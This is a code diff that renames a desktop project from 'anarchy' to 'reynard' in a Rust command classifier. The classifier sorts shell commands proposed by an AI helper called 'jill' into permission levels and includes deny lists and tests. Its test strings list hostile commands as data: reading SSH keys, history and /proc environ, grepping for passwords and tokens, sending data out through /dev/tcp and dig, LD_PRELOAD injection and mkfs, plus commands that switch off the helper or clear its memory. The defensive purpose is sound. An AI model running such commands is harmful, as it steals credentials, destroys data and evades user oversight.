@@ -260,9 +260,9 @@ const EACH: &[(&[&str], &str)] = &[
             "plugin",
             "plugin-add",
             "plugin-enable",
-            "anarchy-plugin-add",
-            "anarchy-plugin-enable",
-            "anarchy-shell",
+            "reynard-plugin-add",
+            "reynard-plugin-enable",
+            "reynard-shell",
         ],
         STARTUP,
     ),
@@ -288,7 +288,7 @@ const EACH: &[(&[&str], &str)] = &[
 ];
 
 const NEVER: &[(&[&str], &str)] = &[
-    (&["jill", "anarchy-jill", "anarchy-jill.sock"], OWN),
+    (&["jill", "reynard-jill", "reynard-jill.sock"], OWN),
     (&["sudo", "sudoedit", "doas", "su", "run0"], NO_SUDO),
     (
         &[
@@ -431,11 +431,11 @@ const LOOKS_WITH: &[(&str, &[&str])] = &[
     ("bluetoothctl", &["devices", "show", "info", "list"]),
     ("upower", &["-e", "-i", "-d"]),
     ("ip", &["addr", "a", "address", "link", "route", "-br"]),
-    ("anarchy", &[]),
+    ("reynard", &[]),
 ];
 
-/// Anarchy's own commands that show something or change a small setting.
-const ANARCHY: &[&str] = &[
+/// Reynard's own commands that show something or change a small setting.
+const REYNARD: &[&str] = &[
     "commands",
     "version",
     "version-branch",
@@ -629,12 +629,12 @@ fn unquoted(text: &str) -> String {
     text.chars().filter(|c| !matches!(c, '\\' | '\'' | '"')).collect()
 }
 
-fn anarchy_name(words: &[String]) -> Option<String> {
+fn reynard_name(words: &[String]) -> Option<String> {
     let name = Path::new(&words[0]).file_name()?.to_str()?;
-    if let Some(rest) = name.strip_prefix("anarchy-") {
+    if let Some(rest) = name.strip_prefix("reynard-") {
         return Some(rest.to_owned());
     }
-    (name == "anarchy").then(|| {
+    (name == "reynard").then(|| {
         words[1..]
             .iter()
             .take_while(|w| !w.starts_with('-') && w.chars().all(|c| c.is_ascii_lowercase() || c == '-'))
@@ -698,12 +698,12 @@ fn looks_only(words: &[String]) -> bool {
         }
         "gsettings" => args.first().is_some_and(|a| a == "get" || a.starts_with("list")),
         _ => {
-            if let Some(rest) = anarchy_name(words) {
+            if let Some(rest) = reynard_name(words) {
                 let shown = rest.is_empty() || args.iter().any(|a| a == "--help");
                 // The longest known name the words start with, so a theme's
                 // own name is not taken for part of the command.
                 return shown
-                    || ANARCHY.iter().any(|k| rest == *k || rest.strip_prefix(k).is_some_and(|r| r.starts_with('-')));
+                    || REYNARD.iter().any(|k| rest == *k || rest.strip_prefix(k).is_some_and(|r| r.starts_with('-')));
             }
             if let Some((_, with)) = LOOKS_WITH.iter().find(|(n, _)| *n == name) {
                 let first = args
@@ -838,7 +838,7 @@ fn searches_everything(words: &[String]) -> bool {
 
 /// Her own folder, socket and settings, which no action may touch.
 fn own(text: &str) -> bool {
-    ["anarchy/jill", "anarchy-jill", "jill.json", "anarchy.jill", "toggle-jill", "toggle jill"]
+    ["reynard/jill", "reynard-jill", "jill.json", "reynard.jill", "toggle-jill", "toggle jill"]
         .iter()
         .any(|n| text.contains(n))
 }
@@ -918,8 +918,8 @@ const STARTUP_PLACES: &[&str] = &[
     ".config/environment.d",
     ".config/uwsm",
     ".config/hypr",
-    ".config/anarchy/hooks",
-    ".config/anarchy/plugins",
+    ".config/reynard/hooks",
+    ".config/reynard/plugins",
     ".local/share/mise",
     ".git/",
     ".lua",
@@ -1027,8 +1027,8 @@ mod tests {
             "cat ~/.s*/id*",
             "cat ~/.[s]sh/x",
             "cat ~/.config/g?/hosts.yml",
-            "ls ~/.local/share/anarchy/j*",
-            "cp x ~/.local/share/anarchy/ji?l/memory.db",
+            "ls ~/.local/share/reynard/j*",
+            "cp x ~/.local/share/reynard/ji?l/memory.db",
             "grep -r password ~",
             "grep -rn password",
             "grep -r token ~/.config",
@@ -1039,8 +1039,8 @@ mod tests {
             "cat ~/.bash_history",
             "echo x > /dev/tcp/1.2.3.4/80",
             "dig secret.example.com",
-            "anarchy plugin add x",
-            "anarchy-shell shell setPluginEnabled x true",
+            "reynard plugin add x",
+            "reynard-shell shell setPluginEnabled x true",
             "printenv",
         ] {
             assert!(matches!(command(text), Level::Each(_)), "{text}: {:?}", command(text));
@@ -1058,8 +1058,8 @@ mod tests {
             assert_eq!(command(text), Level::Free, "{text}");
         }
         for path in [
-            "/home/a/.config/anarchy/themes/x/hyprland.lua",
-            "/home/a/.local/state/anarchy/current/theme/hyprland.lua",
+            "/home/a/.config/reynard/themes/x/hyprland.lua",
+            "/home/a/.local/state/reynard/current/theme/hyprland.lua",
             "/home/a/.local/share/mise/shims/claude",
             "/home/a/x/.git/hooks/pre-commit",
         ] {
@@ -1075,17 +1075,17 @@ mod tests {
             "find ~/Downloads -size +100M -printf '%s %p\\n'",
             "find ~ -mindepth 1 -maxdepth 1 \\( -type d -o -type l \\) -printf \"%y %f -> %l\\n\"",
             "df -h && free -h",
-            "anarchy theme set tokyo-night",
-            "anarchy-theme-set 'Tokyo Night'",
-            "anarchy audio output volume +5",
-            "anarchy software --help",
+            "reynard theme set tokyo-night",
+            "reynard-theme-set 'Tokyo Night'",
+            "reynard audio output volume +5",
+            "reynard software --help",
             "systemctl --user status voxtype",
             "hyprctl -j clients",
             "grep -rn 'a | b; c' notes.txt # a remark",
             "rpm -qa",
             "find ~/Downloads -type f 2>/dev/null | sort -n",
             "ls >/dev/null 2>&1; df &> /dev/null",
-            "anarchy reminder 10 'ask su about the time'",
+            "reynard reminder 10 'ask su about the time'",
         ] {
             assert_eq!(level(text), "free", "{text}");
         }
@@ -1098,7 +1098,7 @@ mod tests {
             "cp a.txt b.txt",
             "mv ~/Downloads/a.iso ~/Isos/",
             "gio trash ~/Downloads/a.iso",
-            "anarchy software install steam",
+            "reynard software install steam",
             "flatpak install flathub org.gimp.GIMP",
             "ls > list.txt",
             "ls 2>/dev/null2",
@@ -1149,7 +1149,7 @@ mod tests {
             "cp ~/.ssh/id_ed25519 /tmp/x",
             "cat /proc/1/environ",
             "mkfs.ext4 /dev/sda1",
-            "anarchy launch tui rmthing",
+            "reynard launch tui rmthing",
             "env ls",
             "LD_PRELOAD=./x.so ls",
             "busybox rm x",
@@ -1172,10 +1172,10 @@ mod tests {
             "jill answer yes",
             "jill memory clear",
             "jill jobs delete x",
-            "anarchy jill ask x",
-            "anarchy toggle jill off",
-            "anarchy-shell anarchy.jill allow",
-            "cat ~/.local/share/anarchy/jill/memory.db",
+            "reynard jill ask x",
+            "reynard toggle jill off",
+            "reynard-shell reynard.jill allow",
+            "cat ~/.local/share/reynard/jill/memory.db",
             "wtype hello",
             "hyprctl dispatch sendshortcut SUPER,Q,",
             "loginctl unlock-session",
@@ -1203,7 +1203,7 @@ mod tests {
         for bad in ["a.txt", "~/../x", "~root/x", "~/broken"] {
             assert_eq!(real_path(bad, &home), None, "{bad}");
         }
-        assert!(matches!(change(Path::new("/home/a/.local/share/anarchy/jill/memory.db")), Level::Never(_)));
+        assert!(matches!(change(Path::new("/home/a/.local/share/reynard/jill/memory.db")), Level::Never(_)));
         assert_eq!(change(&home.join("Documents/a.txt")), Level::Major);
     }
 
